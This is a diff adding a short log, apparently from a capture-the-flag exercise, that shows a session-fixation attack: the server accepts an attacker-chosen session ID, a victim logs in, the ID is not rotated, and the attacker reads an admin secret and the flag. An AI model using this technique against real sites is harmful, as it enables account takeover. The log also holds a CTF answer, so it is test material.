@@ -1,0 +1,9 @@
+[*] Does the server accept a session ID we choose?
+    response: {'sid': 'attacker-chosen-123'}
+    Set-Cookie: SID=attacker-chosen-123; Path=/
+[*] Victim opens our link (sid fixed), then logs in normally
+    victim login: {'ok': True}
+    victim cookie after login: attacker-chosen-123
+[*] Session ID was not rotated on login. Attacker uses the same SID
+    attacker view: {'secret': 'FLAG{rotate_session_on_login}', 'user': 'admin'}
+[+] FLAG: FLAG{rotate_session_on_login}
